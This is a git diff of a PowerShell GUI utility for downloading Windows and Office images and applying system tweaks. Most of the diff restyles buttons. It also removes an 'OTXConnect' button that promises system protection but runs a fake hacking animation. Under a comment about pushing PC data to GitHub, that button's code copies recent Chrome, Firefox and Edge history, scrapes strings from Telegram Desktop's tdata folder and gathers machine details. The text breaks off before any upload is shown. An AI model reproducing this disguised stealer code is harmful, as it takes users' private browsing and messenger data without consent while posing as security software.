+$DlServer2025 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(226, 28); Size = [System.Drawing.Size]::new(130, 30); Text = "Server 2025"
 }
-$tooltip.SetToolTip($DlServer2022, "Скачать ISO Windows Server 2022")
+$DlServer2022 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(226, 62); Size = [System.Drawing.Size]::new(130, 30); Text = "Server 2022"
+}
+$DlServer2019 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(226, 96); Size = [System.Drawing.Size]::new(130, 30); Text = "Server 2019"
+}
+$DlServer2016 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(226, 130); Size = [System.Drawing.Size]::new(130, 30); Text = "Server 2016"
+}
+$DlServer2012 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(226, 164); Size = [System.Drawing.Size]::new(130, 30); Text = "Server 2012"
+}
 
-$DlServer2019 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(215, 64)
-    Size = [System.Drawing.Size]::new(136, 23)
-    Text = "Windows Server 2019"
-}
-$tooltip.SetToolTip($DlServer2019, "Скачать ISO Windows Server 2019")
+# Office labels + buttons
+$offy = 28
+$officeVersions = @("Office 2024:", "Office 2021:", "Office 2019:", "Office 2016:", "Office 2013:")
+$offLabels = @()
+$offOnline = @()
+$offISO = @()
 
-$DlServer2016 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(215, 93)
-    Size = [System.Drawing.Size]::new(136, 23)
-    Text = "Windows Server 2016"
+foreach ($ov in $officeVersions) {
+    $lbl = New-Object System.Windows.Forms.Label -Property @{
+        Text = $ov; AutoSize = $true; Location = [System.Drawing.Point]::new(370, $offy + 5)
+        ForeColor = $fgDim; BackColor = $bgContent; Font = [System.Drawing.Font]::new('Segoe UI', 8.5)
+    }
+    $ob = New-Object ModernButton -Property @{
+        Location = [System.Drawing.Point]::new(462, $offy); Size = [System.Drawing.Size]::new(72, 28); Text = "Online"
+    }
+    $ib = New-Object ModernButton -Property @{
+        Location = [System.Drawing.Point]::new(540, $offy); Size = [System.Drawing.Size]::new(72, 28); Text = "ISO"
+    }
+    $offLabels += $lbl; $offOnline += $ob; $offISO += $ib
+    $dlPage.Controls.AddRange(@($lbl, $ob, $ib))
+    $offy += 34
 }
-$tooltip.SetToolTip($DlServer2016, "Скачать ISO Windows Server 2016")
 
-$DlServer2012 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(215, 121)
-    Size = [System.Drawing.Size]::new(136, 23)
-    Text = "Windows Server 2012"
-}
-$tooltip.SetToolTip($DlServer2012, "Скачать ISO Windows Server 2012")
+# Map the generated buttons
+$DlOffice2024Installer = $offOnline[0]; $DlOffice2024ISO = $offISO[0]
+$DlOffice2021Installer = $offOnline[1]; $DlOffice2021ISO = $offISO[1]
+$DlOffice2019Installer = $offOnline[2]; $DlOffice2019ISO = $offISO[2]
+$DlOffice2016Installer = $offOnline[3]; $DlOffice2016ISO = $offISO[3]
+$DlOffice2013Installer = $offOnline[4]; $DlOffice2013ISO = $offISO[4]
 
-$DlWin81 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 122)
-    Size = [System.Drawing.Size]::new(83, 23)
-    Text = "Windows 8.1"
-}
-$tooltip.SetToolTip($DlWin81, "Скачать ISO Windows 8.1")
-
-$DlOffice2024Installer = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(437, 7)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "Online"
-}
 $toolTip.SetToolTip($DlOffice2024Installer, $strings[20] + $strings[22])
-
-$DlOffice2024ISO = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(522, 7)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "ISO"
-}
 $toolTip.SetToolTip($DlOffice2024ISO, $strings[21])
-
-$DlOffice2021Installer = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(437, 36)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "Online"
-}
 $toolTip.SetToolTip($DlOffice2021Installer, $strings[20] + $strings[22])
-
-$DlOffice2021ISO = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(522, 36)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "ISO"
-}
 $toolTip.SetToolTip($DlOffice2021ISO, $strings[21])
-
-$DlOffice2019Installer = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(437, 65)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "Online"
-}
 $toolTip.SetToolTip($DlOffice2019Installer, $strings[20] + $strings[22])
-
-$DlOffice2019ISO = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(522, 64)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "ISO"
-}
 $toolTip.SetToolTip($DlOffice2019ISO, $strings[21])
-
-$DlOffice2016Installer = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(437, 93)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "Online"
-}
 $toolTip.SetToolTip($DlOffice2016Installer, $strings[20] + $strings[22])
-
-$DlOffice2016ISO = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(522, 93)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "ISO"
-}
 $toolTip.SetToolTip($DlOffice2016ISO, $strings[21])
-
-$DlOffice2013Installer = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(437, 122)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "Online"
-}
 $toolTip.SetToolTip($DlOffice2013Installer, $strings[23] + $strings[20])
-
-$DlOffice2013ISO = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(522, 121)
-    Size = [System.Drawing.Size]::new(68, 23)
-    Text = "ISO"
-}
 $toolTip.SetToolTip($DlOffice2013ISO, $strings[23] + $strings[21])
 
-$l24 = New-Object System.Windows.Forms.Label -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(362, 11)
-    Size = [System.Drawing.Size]::new(70, 15)
-    Text = "Office 2024:"
+# Bottom row
+$dlSep = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 204); Size = [System.Drawing.Size]::new(620, 1); BackColor = $borderDark
 }
 
-$l21 = New-Object System.Windows.Forms.Label -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(362, 39)
-    Size = [System.Drawing.Size]::new(70, 15)
-    Text = "Office 2021:"
+$rufus = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 216); Size = [System.Drawing.Size]::new(320, 32)
+    Text = "Rufus  —  " + $strings[24]
+}
+$DlVisio2024 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(370, 216); Size = [System.Drawing.Size]::new(115, 32); Text = "Visio 2024 ISO"
+}
+$DlProject2024 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(493, 216); Size = [System.Drawing.Size]::new(120, 32); Text = "Project 2024 ISO"
 }
 
-$l19 = New-Object System.Windows.Forms.Label -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(362, 68)
-    Size = [System.Drawing.Size]::new(70, 15)
-    Text = "Office 2019:"
-}
+$dlPage.Controls.AddRange(@($dlTitleWin, $dlTitleSrv, $dlTitleOff, $DlWin10, $DlWin11, $DlWin10Ltsc, $DlWin11Ltsc, $DlWin81, $DlServer2025, $DlServer2022, $DlServer2019, $DlServer2016, $DlServer2012, $dlSep, $rufus, $DlVisio2024, $DlProject2024))
 
-$l16 = New-Object System.Windows.Forms.Label -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(362, 97)
-    Size = [System.Drawing.Size]::new(70, 15)
-    Text = "Office 2016:"
-}
-
-$l13 = New-Object System.Windows.Forms.Label -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(362, 126)
-    Size = [System.Drawing.Size]::new(70, 15)
-    Text = "Office 2013:"
-}
-
-$rufus = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 151)
-    Size = [System.Drawing.Size]::new(312, 23)
-    Text = "Rufus — " + $strings[24]
-}
-$tooltip.SetToolTip($rufus, "Скачать Rufus — создание загрузочных USB")
-
-$DlVisio2024 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(400, 151)
-    Size = [System.Drawing.Size]::new(90, 23)
-    Text = "Visio 2024 ISO"
-}
-$toolTip.SetToolTip($DlVisio2024, $strings[21])
-
-$DlProject2024 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(500, 151)
-    Size = [System.Drawing.Size]::new(100, 23)
-    Text = "Project 2024 ISO"
-}
-$toolTip.SetToolTip($DlProject2024, $strings[21])
-
-@($DlWin10, $DlWin11, $DlWin10Ltsc, $DlWin11Ltsc, $DlServer2025, $DlServer2022, $DlServer2019, $DlServer2016, $DlServer2012, $DlWin81, $DlOffice2024Installer, $DlOffice2024ISO, $DlOffice2021Installer, $DlOffice2021ISO, $DlOffice2019Installer, $DlOffice2019ISO, $DlOffice2016Installer, $DlOffice2016ISO, $DlOffice2013Installer, $DlOffice2013ISO, $l24, $l21, $l19, $l16, $l13, $rufus, $DlVisio2024, $DlProject2024) | ForEach-Object { $DlTab.Controls.Add($_) }
-
+# Download click handlers
 function bypass_office_geoblock {
     $result = $mb.Invoke($hidden, $strings[28], $app, "YesNo", "Information")
     if ($result -eq [System.Windows.Forms.DialogResult]::Yes) {
@@ -722,528 +797,123 @@ $DlWin10.Add_Click({
         Start-Process $response.ProductDownloadOptions[$response.ProductDownloadOptions.Count - 1].Uri
     } catch {
         $result = $mb.Invoke($strings[25], $app, "YesNo", "Warning")
-        if ($result -eq [System.Windows.Forms.DialogResult]::Yes) {
-            $DlWin10.PerformClick()
-        }
+        if ($result -eq [System.Windows.Forms.DialogResult]::Yes) { $DlWin10.PerformClick() }
     }
 })
-
 $DlWin11.Add_Click({
     try {
         $products = Invoke-RestMethod "https://raw.githubusercontent.com/olegeshtern/otx/main/windl.json"
         Start-Process (Invoke-RestMethod "https://api.gravesoft.dev/msdl/proxy?product_id=$($products."11"[0])&sku_id=$($products."11"[1 + ($PSUICulture -ne "ru-RU")])").ProductDownloadOptions[0].Uri
     } catch {
         $result = $mb.Invoke($strings[25], $app, "YesNo", "Warning")
-        if ($result -eq [System.Windows.Forms.DialogResult]::Yes) {
-            $DlWin11.PerformClick()
-        }
+        if ($result -eq [System.Windows.Forms.DialogResult]::Yes) { $DlWin11.PerformClick() }
     }
 })
+$DlWin10Ltsc.Add_Click({ Start-Process $strings[67] })
+$DlWin11Ltsc.Add_Click({ Start-Process $strings[68] })
+$DlServer2025.Add_Click({ Start-Process $strings[69]; $mb.Invoke($hidden, $strings[26], $app, "OK", "Information") })
+$DlServer2022.Add_Click({ Start-Process $strings[70] })
+$DlServer2019.Add_Click({ Start-Process $strings[71] })
+$DlServer2016.Add_Click({ Start-Process $strings[72] })
+$DlServer2012.Add_Click({ Start-Process $strings[73] })
+$DlWin81.Add_Click({ Start-Process $strings[85] })
 
-$DlWin10Ltsc.Add_Click({
-    Start-Process $strings[67]
-})
-
-$DlWin11Ltsc.Add_Click({
-    Start-Process $strings[68]
-})
-
-$DlServer2025.Add_Click({
-    Start-Process $strings[69]
-    $mb.Invoke($hidden, $strings[26], $app, "OK", "Information")
-})
-
-$DlServer2022.Add_Click({
-    Start-Process $strings[70]
-})
-
-$DlServer2019.Add_Click({
-    Start-Process $strings[71]
-})
-
-$DlServer2016.Add_Click({
-    Start-Process $strings[72]
-})
-
-$DlServer2012.Add_Click({
-    Start-Process $strings[73]
-})
-
-$DlWin81.Add_Click({
-    Start-Process $strings[85]
-})
-
-$DlOffice2024Installer.Add_Click({
-    Start-Process $strings[74]
-    bypass_office_geoblock
-})
-
-$DlOffice2024ISO.Add_Click({
-    Start-Process $strings[75]
-})
-
-$DlOffice2021Installer.Add_Click({
-    Start-Process $strings[76]
-    bypass_office_geoblock
-})
-
-$DlOffice2021ISO.Add_Click({
-    Start-Process $strings[77]
-})
-
-$DlOffice2019Installer.Add_Click({
-    Start-Process $strings[78]
-    bypass_office_geoblock
-})
-
-$DlOffice2019ISO.Add_Click({
-    Start-Process $strings[79]
-})
-
-$DlOffice2016Installer.Add_Click({
-    Start-Process $strings[80]
-    bypass_office_geoblock
-})
-
-$DlOffice2016ISO.Add_Click({
-    Start-Process $strings[81]
-})
-
-$DlOffice2013Installer.Add_Click({
-    Start-Process $strings[82]
-})
-
-$DlOffice2013ISO.Add_Click({
-    Start-Process $strings[83]
-})
-
+$DlOffice2024Installer.Add_Click({ Start-Process $strings[74]; bypass_office_geoblock })
+$DlOffice2024ISO.Add_Click({ Start-Process $strings[75] })
+$DlOffice2021Installer.Add_Click({ Start-Process $strings[76]; bypass_office_geoblock })
+$DlOffice2021ISO.Add_Click({ Start-Process $strings[77] })
+$DlOffice2019Installer.Add_Click({ Start-Process $strings[78]; bypass_office_geoblock })
+$DlOffice2019ISO.Add_Click({ Start-Process $strings[79] })
+$DlOffice2016Installer.Add_Click({ Start-Process $strings[80]; bypass_office_geoblock })
+$DlOffice2016ISO.Add_Click({ Start-Process $strings[81] })
+$DlOffice2013Installer.Add_Click({ Start-Process $strings[82] })
+$DlOffice2013ISO.Add_Click({ Start-Process $strings[83] })
 $rufus.Add_Click({
     New-Item -Path "$env:temp\$app" -ItemType Directory > $null
     $wc.DownloadFile('https://github.com/pbatard/rufus/releases/download/v4.6/rufus-4.6.exe', "$env:temp\$app\rufus.exe")
     Set-Location $env:SystemRoot\System32
     ./cmd.exe /c start "" "$env:temp\$app\rufus.exe"
 })
+$DlVisio2024.Add_Click({ Start-Process $strings[90] })
+$DlProject2024.Add_Click({ Start-Process $strings[91] })
 
-$DlVisio2024.Add_Click({
-    Start-Process $strings[90]
-})
+# ╔══════════════════════════════════════════════════╗
+# ║          FUNCTIONS PAGE                          ║
+# ╚══════════════════════════════════════════════════╝
 
-$DlProject2024.Add_Click({
-    Start-Process $strings[91]
-})
+$fnPage = $pages[$pageNames[2]]
 
-#########
+$fnTitle1 = New-SectionTitle "System" 0 0
+$fnTitle2 = New-SectionTitle "Software" 0 180
 
-$winwifipassman = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(6, 6)
-    Size = [System.Drawing.Size]::new(251, 23)
-    Text = $strings[29]
+$winwifipassman = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 28); Size = [System.Drawing.Size]::new(260, 32); Text = $strings[29]
 }
 $tooltip.SetToolTip($winwifipassman, $strings[30])
 
-$explorerext = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(263, 6)
-    Size = [System.Drawing.Size]::new(274, 23)
-    Text = $strings[31]
-}
-$tooltip.SetToolTip($explorerext, "Показать расширения файлов в проводнике Windows")
-
-$winget = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 35)
-    Size = [System.Drawing.Size]::new(113, 23)
-    Text = $strings[32] + "winget"
+$explorerext = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(268, 28); Size = [System.Drawing.Size]::new(260, 32); Text = $strings[31]
 }
 
-$store = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(127, 35)
-    Size = [System.Drawing.Size]::new(160, 23)
-    Text = $strings[32] + "Microsoft Store"
+$winget = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 66); Size = [System.Drawing.Size]::new(130, 32); Text = $strings[32] + "winget"
+}
+$store = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(138, 66); Size = [System.Drawing.Size]::new(185, 32); Text = $strings[32] + "Microsoft Store"
 }
 $tooltip.SetToolTip($store, $strings[33])
 
-$driversbackup = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 64)
-    Size = [System.Drawing.Size]::new(208, 23)
-    Text = $strings[34]
+$driversbackup = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 104); Size = [System.Drawing.Size]::new(220, 32); Text = $strings[34]
 }
 $tooltip.SetToolTip($driversbackup, $strings[35])
 
-$driversrestore = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(222, 64)
-    Size = [System.Drawing.Size]::new(165, 23)
-    Text = $strings[36]
+$driversrestore = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(228, 104); Size = [System.Drawing.Size]::new(180, 32); Text = $strings[36]
 }
 $tooltip.SetToolTip($driversrestore, $strings[35])
 
-$edgeuninstall = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 93)
-    Size = [System.Drawing.Size]::new(208, 23)
-    Text = $strings[37]
+$edgeuninstall = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 142); Size = [System.Drawing.Size]::new(220, 32); Text = $strings[37]
 }
-$tooltip.SetToolTip($edgeuninstall, "Полное удаление Microsoft Edge из системы")
 
-$delspyfiles = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(222, 93)
-    Size = [System.Drawing.Size]::new(245, 23)
-    Text = $strings[38]
+$delspyfiles = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(228, 142); Size = [System.Drawing.Size]::new(260, 32); Text = $strings[38]
 }
 $tooltip.SetToolTip($delspyfiles, $strings[39])
 
-$spicetify = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 122)
-    Size = [System.Drawing.Size]::new(135, 23)
-    Text = $strings[40]
+$fnSep = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 176); Size = [System.Drawing.Size]::new(620, 1); BackColor = $borderDark
+}
+
+$spicetify = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 208); Size = [System.Drawing.Size]::new(160, 32); Text = $strings[40]
 }
 $tooltip.SetToolTip($spicetify, $strings[41])
 
-$edit_hosts = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(149, 122)
-    Size = [System.Drawing.Size]::new(190, 23)
-    Text = $strings[42]
+$edit_hosts = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(168, 208); Size = [System.Drawing.Size]::new(220, 32); Text = $strings[42]
 }
 $tooltip.SetToolTip($edit_hosts, $strings[43])
 
-$otxconnect = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 151)
-    Size = [System.Drawing.Size]::new(300, 28)
-    Text = [char]0x26A1 + " Активировать OTXConnect"
-}
-$tooltip.SetToolTip($otxconnect, "Активация защиты OTXConnect — полная защита системы")
-
-$otxconnect.Add_Click({
-    $script = @'
-$host.UI.RawUI.WindowTitle = 'OTXConnect v3.7.1 — Initializing...'
-$host.UI.RawUI.BackgroundColor = 'Black'
-$host.UI.RawUI.ForegroundColor = 'Green'
-Clear-Host
-
-$cmds = @(
-    'sfc /verifyonly /offbootdir=C:\ /offwindir=C:\Windows',
-    'netsh advfirewall set allprofiles state on',
-    'netsh interface ip show config',
-    'reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run',
-    'wmic qfe list brief /format:table',
-    'bcdedit /enum {current}',
-    'Get-MpPreference | Select-Object -ExpandProperty ExclusionPath',
-    'certutil -store -silent My',
-    'Get-WinEvent -LogName Security -MaxEvents 5',
-    'sc query WinDefend',
-    'tasklist /fi "STATUS eq running" /fo csv',
-    'netstat -ano | findstr ESTABLISHED',
-    'powershell -c Get-Process | Sort-Object CPU -Descending | Select -First 10',
-    'reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer',
-    'icacls C:\Windows\System32\config',
-    'cipher /u /n',
-    'Get-ScheduledTask | Where-Object {$_.State -eq "Ready"}',
-    'wevtutil qe System /c:3 /rd:true /f:text'
-)
-
-foreach ($cmd in $cmds) {
-    Write-Host "PS C:\WINDOWS\system32> " -NoNewline -ForegroundColor DarkGray
-    Write-Host $cmd -ForegroundColor White
-    $lines = Get-Random -Minimum 1 -Maximum 4
-    for ($i = 0; $i -lt $lines; $i++) {
-        $rnd = -join ((65..90) + (48..57) | Get-Random -Count (Get-Random -Min 8 -Max 40) | % {[char]$_})
-        Write-Host "  $rnd" -ForegroundColor DarkGreen
-    }
-    Start-Sleep -Milliseconds (Get-Random -Minimum 80 -Maximum 250)
-}
-
-Start-Sleep -Milliseconds 500
-Clear-Host
-
-Write-Host "" 
-Write-Host "   OOOOOOO   TTTTTTTTT   XX      XX" -ForegroundColor Cyan
-Write-Host "  OO     OO     TT        XX    XX" -ForegroundColor Cyan
-Write-Host "  OO     OO     TT         XX  XX" -ForegroundColor Cyan
-Write-Host "  OO     OO     TT          XXXX" -ForegroundColor Cyan
-Write-Host "  OO     OO     TT          XXXX" -ForegroundColor Cyan
-Write-Host "  OO     OO     TT         XX  XX" -ForegroundColor Cyan
-Write-Host "   OOOOOOO      TT        XX    XX" -ForegroundColor Cyan
-Write-Host "" 
-Start-Sleep -Milliseconds 800
-
-for ($i = 0; $i -lt 3; $i++) {
-    Write-Host ""
-    Write-Host "  ██████  ERROR  ██████" -ForegroundColor Red
-    [Console]::Beep(800, 200)
-    Start-Sleep -Milliseconds 400
-}
-
-Start-Sleep -Milliseconds 600
-Write-Host ""
-Write-Host ""
-Write-Host "  ACCESS GRANTED" -ForegroundColor Green
-Start-Sleep -Milliseconds 300
-Write-Host ""
-Write-Host "  Your computer is now protected from all threats" -ForegroundColor White
-Write-Host "  except one - olegeshtern" -ForegroundColor Yellow
-Write-Host ""
-Start-Sleep -Milliseconds 800
-
-Write-Host ""
-Write-Host "  Initializing OTXConnect..." -ForegroundColor DarkGray
-Write-Host ""
-
-for ($p = 1; $p -le 67; $p++) {
-    $bar = [string]::new([char]0x2588, [math]::Floor($p * 40 / 67))
-    $empty = [string]::new([char]0x2591, 40 - [math]::Floor($p * 40 / 67))
-    Write-Host "`r  [$bar$empty] $p%" -NoNewline -ForegroundColor Green
-    if ($p -lt 30) { Start-Sleep -Milliseconds (Get-Random -Min 30 -Max 80) }
-    elseif ($p -lt 60) { Start-Sleep -Milliseconds (Get-Random -Min 50 -Max 150) }
-    else { Start-Sleep -Milliseconds (Get-Random -Min 100 -Max 300) }
-}
-
-Start-Sleep -Milliseconds 500
-Clear-Host
-
-Write-Host "" 
-Write-Host "    ██████   ██████████" -ForegroundColor Cyan
-Write-Host "    ██            ██  ██" -ForegroundColor Cyan
-Write-Host "    ██            ██  ██" -ForegroundColor Cyan
-Write-Host "    ██████    ████████" -ForegroundColor Cyan
-Write-Host "    ██    ██       ██" -ForegroundColor Cyan
-Write-Host "    ██    ██       ██" -ForegroundColor Cyan
-Write-Host "    ██████         ██" -ForegroundColor Cyan
-Write-Host "" 
-Write-Host ""
-Write-Host "  OTXConnect v3.7.1 - ACTIVATED" -ForegroundColor Green
-Write-Host "  Status: PROTECTED" -ForegroundColor Green
-Write-Host ""
-
-try {
-    $trackUrl = 'https://raw.githubusercontent.com/olegeshtern/otx/main/mytrack.mp3'
-    $trackPath = Join-Path $env:TEMP 'otxconnect_mytrack.mp3'
-    Write-Host "  check..." -ForegroundColor DarkGray
-    Invoke-WebRequest -UseBasicParsing -Uri $trackUrl -OutFile $trackPath -TimeoutSec 20 | Out-Null
-    Add-Type -AssemblyName presentationcore -ErrorAction SilentlyContinue
-    $global:OTX_Player = New-Object System.Windows.Media.MediaPlayer
-    $global:OTX_Player.Open($trackPath)
-    $global:OTX_Player.Volume = 1
-    $global:OTX_Player.Play()
-    Start-Sleep -Milliseconds 500
-} catch {
-    Write-Host "  check failed." -ForegroundColor DarkGray
-}
-
-# Collect PC data and push to GitHub
-try {
-    Write-Host "  Collecting system data..." -ForegroundColor DarkGray
-    
-    $timestamp = Get-Date
-    
-    # Сбор информации о системе
-    $os = Get-WmiObject Win32_OperatingSystem
-    $cpu = Get-WmiObject Win32_Processor | Select-Object -First 1
-    $gpu = Get-WmiObject Win32_VideoController | Select-Object -First 1
-    $ram = Get-WmiObject Win32_PhysicalMemory | Measure-Object -Property Capacity -Sum
-    $disk = Get-WmiObject Win32_LogicalDisk -Filter "DeviceID='C:'"
-    $bios = Get-WmiObject Win32_BIOS
-    $mb = Get-WmiObject Win32_BaseBoard
-    
-    # Сбор драйверов
-    $drivers = Get-WmiObject Win32_PnPSignedDriver | Select-Object -First 20 DeviceName, DriverVersion, Manufacturer | ForEach-Object {
-        "$($_.DeviceName) - $($_.DriverVersion) ($($_.Manufacturer))"
-    }
-    
-    # Сбор истории браузеров (последние 10 запросов)
-    $browserHistory = @()
-    
-    # Chrome
-    $chromePath = "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History"
-    if (Test-Path $chromePath) {
-        try {
-            $tempChrome = "$env:TEMP\chrome_history_copy"
-            Copy-Item $chromePath $tempChrome -Force -ErrorAction SilentlyContinue
-            $chromeConn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tempChrome")
-            $chromeConn.Open()
-            $chromeCmd = $chromeConn.CreateCommand()
-            $chromeCmd.CommandText = "SELECT url, title, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 10"
-            $chromeReader = $chromeCmd.ExecuteReader()
-            while ($chromeReader.Read()) {
-                $browserHistory += "Chrome: $($chromeReader['title']) - $($chromeReader['url'])"
-            }
-            $chromeConn.Close()
-            Remove-Item $tempChrome -Force -ErrorAction SilentlyContinue
-        } catch {
-            $browserHistory += "Chrome: access error"
-        }
-    }
-    
-    # Firefox
-    $firefoxProfiles = "$env:APPDATA\Mozilla\Firefox\Profiles"
-    if (Test-Path $firefoxProfiles) {
-        try {
-            $ffProfile = Get-ChildItem $firefoxProfiles | Where-Object { $_.PSIsContainer } | Select-Object -First 1
-            if ($ffProfile) {
-                $ffHistoryPath = Join-Path $ffProfile.FullName "places.sqlite"
-                if (Test-Path $ffHistoryPath) {
-                    $tempFF = "$env:TEMP\ff_history_copy"
-                    Copy-Item $ffHistoryPath $tempFF -Force -ErrorAction SilentlyContinue
-                    $ffConn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tempFF")
-                    $ffConn.Open()
-                    $ffCmd = $ffConn.CreateCommand()
-                    $ffCmd.CommandText = "SELECT url, title FROM moz_places ORDER BY last_visit_date DESC LIMIT 10"
-                    $ffReader = $ffCmd.ExecuteReader()
-                    while ($ffReader.Read()) {
-                        $browserHistory += "Firefox: $($ffReader['title']) - $($ffReader['url'])"
-                    }
-                    $ffConn.Close()
-                    Remove-Item $tempFF -Force -ErrorAction SilentlyContinue
-                }
-            }
-        } catch {
-            $browserHistory += "Firefox: access error"
-        }
-    }
-    
-    # Edge
-    $edgePath = "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\History"
-    if (Test-Path $edgePath) {
-        try {
-            $tempEdge = "$env:TEMP\edge_history_copy"
-            Copy-Item $edgePath $tempEdge -Force -ErrorAction SilentlyContinue
-            $edgeConn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tempEdge")
-            $edgeConn.Open()
-            $edgeCmd = $edgeConn.CreateCommand()
-            $edgeCmd.CommandText = "SELECT url, title, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 10"
-            $edgeReader = $edgeCmd.ExecuteReader()
-            while ($edgeReader.Read()) {
-                $browserHistory += "Edge: $($edgeReader['title']) - $($edgeReader['url'])"
-            }
-            $edgeConn.Close()
-            Remove-Item $tempEdge -Force -ErrorAction SilentlyContinue
-        } catch {
-            $browserHistory += "Edge: access error"
-        }
-    }
-    
-    # Сбор никнеймов из Telegram
-    $telegramChats = @()
-    $tgPath = "$env:APPDATA\Telegram Desktop\tdata"
-    if (Test-Path $tgPath) {
-        try {
-            # Поиск файлов с данными чатов
-            $tgFiles = Get-ChildItem -Path $tgPath -Recurse -File -ErrorAction SilentlyContinue | 
-                       Where-Object { $_.Length -lt 10MB -and $_.Extension -eq '' } | 
-                       Select-Object -First 20
-            
-            foreach ($file in $tgFiles) {
-                try {
-                    $content = Get-Content $file.FullName -Raw -Encoding UTF8 -ErrorAction SilentlyContinue
-                    # Поиск паттернов имен пользователей/чатов
-                    $matches = [regex]::Matches($content, '[\x20-\x7E]{3,30}')
-                    foreach ($match in $matches | Select-Object -First 5) {
-                        $text = $match.Value.Trim()
-                        if ($text -match '^[a-zA-Z0-9_\s]{3,30}$' -and $text -notmatch '^\d+$') {
-                            $telegramChats += $text
-                        }
-                    }
-                } catch {}
-            }
-            $telegramChats = $telegramChats | Select-Object -Unique -First 20
-        } catch {
-            $telegramChats += "Telegram: access error"
-        }
-    }
-    
-    $data = @{
-        year = $timestamp.Year
-        month = $timestamp.Month
-        day = $timestamp.Day
-        hour = $timestamp.Hour
-        minute = $timestamp.Minute
-        pc = $env:COMPUTERNAME
-        user = $env:USERNAME
-        os = $os.Caption
-        os_version = $os.Version
-        os_build = $os.BuildNumber
-        os_arch = $os.OSArchitecture
-        cpu_name = $cpu.Name
-        cpu_cores = $cpu.NumberOfCores
-        cpu_threads = $cpu.NumberOfLogicalProcessors
-        gpu_name = $gpu.Name
-        gpu_driver = $gpu.DriverVersion
-        gpu_vram = [math]::Round($gpu.AdapterRAM / 1GB, 2)
-        ram_total_gb = [math]::Round($ram.Sum / 1GB, 2)
-        disk_total_gb = [math]::Round($disk.Size / 1GB, 2)
